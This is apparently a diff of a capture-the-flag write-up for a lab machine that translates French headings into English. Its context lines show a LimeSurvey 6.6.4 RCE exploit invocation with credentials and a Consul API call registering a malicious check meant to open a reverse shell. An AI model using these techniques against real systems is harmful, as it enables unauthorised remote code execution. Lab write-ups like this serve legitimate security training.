@@ -186,7 +186,7 @@ We found that the version used of LimeSurvey was **6.6.4**, which is vulnerable 
 
 <figure><img src="../../../.gitbook/assets/image (2957).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### Exploitation RCE via un Plugin Malveillant
+### RCE Exploitation via a Malicious Plugin
 
 {% embed url="https://github.com/N4s1rl1/Limesurvey-6.6.4-RCE" %}
 
@@ -228,7 +228,7 @@ python3 exploit.py http://take-survey.heal.htb ralph 147258369 80
 
 <figure><img src="../../../.gitbook/assets/image (2964).png" alt=""><figcaption></figcaption></figure>
 
-#### Traitement de la terminal Linux:
+#### Linux Terminal Stabilization:
 
 ```bash
 script /dev/null -c bash
@@ -288,7 +288,7 @@ curl http://127.0.0.1:8500/v1/agent/self
 
 We obtained an answer confirming that the API was open.
 
-### Exploitation via une Check Malveillante
+### Exploitation via a Malicious Check
 
 We recorded a service with a malicious check using a bash command to open a shell reverse to our machine:
 
@@ -311,7 +311,7 @@ curl -X PUT http://127.0.0.1:8500/v1/agent/service/register -d '{
 }'
 ```
 
-Ce que fait ce payload :
+What this payload does:
 
 * `Check.Args[]`: contains a bash command that opens a **reverse shell**.
 * `Interval`: Sets automatic execution every 10 seconds.
